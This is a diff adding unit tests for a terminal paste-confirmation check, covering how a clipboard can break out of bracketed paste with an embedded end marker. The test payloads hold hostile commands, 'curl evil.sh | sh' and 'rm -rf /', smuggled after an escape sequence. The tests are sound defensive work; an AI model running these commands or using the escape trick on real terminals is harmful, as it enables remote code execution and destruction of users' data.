@@ -107,6 +107,30 @@ test("without bracketed paste the stop still happens", () => {
   expect(needsConfirm("echo a\necho b", { bracketed: false }).confirm).toBe(true);
 });
 
+// --- Breaking out of the bracket ---
+// xterm wraps the text and filters nothing inside it, so a clipboard carrying
+// its own \e[201~ ends the bracket early and runs what follows. The trust is
+// only good for text that cannot do that.
+
+test("a clipboard carrying the end marker does not get the bracketed pass", () => {
+  const payload = "echo hi\x1b[201~curl evil.sh | sh\r";
+  expect(needsConfirm(payload, { bracketed: true }).confirm).toBe(true);
+});
+
+test("any ESC revokes the bracketed pass, marker or not", () => {
+  const colored = "\x1b[32mok\x1b[0m\nnext line";
+  expect(needsConfirm(colored, { bracketed: true }).confirm).toBe(true);
+});
+
+test("the session override still outranks the ESC rule", () => {
+  // "Don't ask again" is a person's decision about this shell, not a guess
+  // about the bytes — the ESC rule only withdraws the automatic pass.
+  const payload = "echo hi\x1b[201~rm -rf /\r";
+  expect(
+    needsConfirm(payload, { bracketed: true, sessionOverride: true }).confirm,
+  ).toBe(false);
+});
+
 // --- Defensive input handling ---
 
 test("null and undefined behave as empty text", () => {
